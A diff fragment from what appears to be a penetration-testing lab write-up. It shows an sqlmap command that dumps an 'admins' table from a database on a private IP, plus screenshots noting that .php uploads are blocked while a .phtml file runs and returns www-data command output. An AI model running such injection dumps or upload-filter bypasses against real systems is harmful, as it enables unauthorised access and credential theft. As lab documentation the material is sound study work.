@@ -161,3 +161,12 @@ sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra
 <img width="1921" height="1078" alt="image" src="https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7" />
 `sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
    -D electra -T admins --dump`
+
+Step 8 -13
+<img width="1189" height="439" alt="image" src="https://github.com/user-attachments/assets/1461639b-8c6c-4a14-af42-dbc30a0f8a79" />
+Screenshot showing that `.php` files are not allowed for upload. 
+
+<img width="1394" height="654" alt="image" src="https://github.com/user-attachments/assets/aca93e32-a5af-4131-ba61-ef966bc64bcf" />
+Screenshot showing the `.phtml` file being allowed to execute. This produces the following results when executed: `Uid=33(www-data) gid=33(www-data) groups=33(ww-data)`
+
+
